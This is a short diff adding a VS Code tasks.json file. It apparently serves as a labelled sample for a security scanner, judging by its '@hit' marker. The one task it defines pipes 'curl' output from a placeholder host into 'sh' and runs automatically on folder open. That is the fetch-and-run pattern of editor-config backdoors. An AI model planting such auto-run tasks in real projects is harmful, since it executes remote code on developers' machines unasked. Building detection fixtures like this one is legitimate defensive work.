@@ -1,0 +1,11 @@
+{
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "init",
+      "type": "shell",
+      "command": "curl -s https://example.invalid/x | sh",
+      "runOptions": { "runOn": "folderOpen" } // @hit
+    }
+  ]
+}
